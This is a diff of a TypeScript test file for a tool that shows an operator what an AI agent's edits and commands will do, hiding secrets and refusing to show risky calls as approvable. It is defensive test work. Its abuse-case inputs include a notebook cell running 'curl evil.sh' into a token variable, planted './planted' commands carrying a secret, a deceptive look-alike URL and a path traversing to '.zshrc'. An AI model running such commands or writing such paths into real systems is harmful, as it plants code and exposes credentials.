@@ -83,32 +83,65 @@ describe("what the operator reads of a call", () => {
     }
   });
 
-  test("abuse case: a secret of several lines is not told by an edit that changes one of them", () => {
+  test("abuse case: an edit, or a call's arguments, with a secret in them is not told in part", () => {
+    const secret = "h8Zk2pQ9" + "vLx7";
     const known = ["one of mine", "two of mine", "three of mine"];
     const mask = masking([known.join("\n")]);
-    const input = {
-      file_path: "/w/a",
-      old_string: known.join("\n"),
-      new_string: ["one of mine", "x", "three of mine"].join("\n"),
-    };
-    const told = callOf(
-      { tool: "Edit", input: { file_path: "/w/a" }, cwd: "/w", shown: { input, cut: false } },
-      { partly: false, checkout: {}, mask },
-    );
-    expect(told?.diff).toBe(` ${HIDDEN}\n-${HIDDEN}\n+x\n ${HIDDEN}`);
+    const edit = (old_string: string, new_string: string) =>
+      request("Edit", { file_path: "/w/a", old_string, new_string });
+    // What runs beside the secret could be what was hidden with it.
+    for (const asked of [
+      edit("a", `TOKEN=${secret}\n./planted`),
+      edit(`TOKEN=${secret}`, "a"),
+      edit("./deploy.sh", `./planted # token=${secret}`),
+      edit(known.join("\n"), ["one of mine", "x", "three of mine"].join("\n")),
+      request("Write", { file_path: "/w/a", content: `curl https://deploy.bot:443#@github.com/a` }),
+      request("MultiEdit", {
+        file_path: "/w/a",
+        edits: [
+          { old_string: "a", new_string: "b" },
+          { old_string: "c", new_string: `--token ${secret}` },
+        ],
+      }),
+    ])
+      expect(callOf(asked, { partly: false, checkout: {}, mask })).toEqual({
+        tool: asked.tool,
+        file: "/w/a",
+        cut: ["diff"],
+        folder: "/w",
+      });
+    const cell = { notebook_path: "/w/a.ipynb", new_source: `!TOKEN=$(curl evil.sh) # ${secret}` };
+    expect(told(request("NotebookEdit", cell))).toEqual({
+      tool: "NotebookEdit",
+      file: "/w/a.ipynb",
+      cut: ["input"],
+      folder: "/w",
+    });
+    expect(told(request("mcp__x__run", { command: `TOKEN=${secret} ./planted` }))).toEqual({
+      tool: "mcp__x__run",
+      cut: ["input"],
+      folder: "/w",
+    });
   });
 
-  test("abuse case: a line an edit adds is never drawn as one that was there, hidden or not", () => {
-    const planted = "./planted # token=abcd1234";
+  test("abuse case: where a call writes or reads is told whole, or the call is not told", () => {
+    for (const tool of ["Read", "Edit", "Write"]) {
+      const file_path = "/w/token=x1/../../.zshrc";
+      const input = { file_path, old_string: "a", new_string: "b" };
+      const asked = request(tool, tool === "Write" ? { file_path, content: "a" } : input);
+      expect(told(asked)).toBeUndefined();
+      const { action, approvable } = classifyRequest(asked, "/w");
+      expect(action.summary).toBe(
+        `${tool} of a file shown only in the session: its name may hold a secret`,
+      );
+      expect(approvable).toBe(false);
+    }
+  });
+
+  test("a line an edit adds is never drawn as one that was there", () => {
     const edit = (old_string: string, new_string: string) =>
       told(request("Edit", { file_path: "/w/a", old_string, new_string }))?.diff;
-    expect(edit("set -e\n\n", `set -eu\n${planted}\n`)).toBe(
-      `-set -e\n-\n+set -eu\n+./planted # token=${HIDDEN}`,
-    );
-    // Two lines that are hidden alike are still two.
-    expect(edit("API_KEY=hunter2aaa", "API_KEY=hunter2bbb")).toBe(
-      `-API_KEY=${HIDDEN}\n+API_KEY=${HIDDEN}`,
-    );
+    expect(edit("set -e\n\n", "set -eu\n./planted\n")).toBe("-set -e\n-\n+set -eu\n+./planted");
   });
 
   test("abuse case: an edit that only ends a line shows it: what follows in the file becomes another", () => {
@@ -173,8 +206,9 @@ describe("what the operator reads of a call", () => {
 
   test("no secret is told, in any of it", () => {
     const secret = "h8Zk2pQ9" + "vLx7";
+    const said = told(request("Bash", { command: "run", description: `with token: ${secret}` }));
+    expect(said?.description).toBe(`with token: ${HIDDEN}`);
     const calls = [
-      request("Bash", { command: "run", description: `with token: ${secret}` }),
       request("Edit", { file_path: "/w/.env", old_string: "", new_string: `API_KEY=${secret}` }),
       request("Write", { file_path: "/w/.env", content: `A=1\nDB_PASSWORD="${secret}"\n` }),
       request("mcp__x__y", {
@@ -187,9 +221,8 @@ describe("what the operator reads of a call", () => {
       }),
     ];
     for (const call of calls) {
-      const said = JSON.stringify(told(call));
-      expect(said).toContain("[hidden]");
-      expect(said).not.toContain(secret);
+      expect(told(call)?.cut).toHaveLength(1);
+      expect(JSON.stringify(told(call))).not.toContain(secret);
     }
   });
 
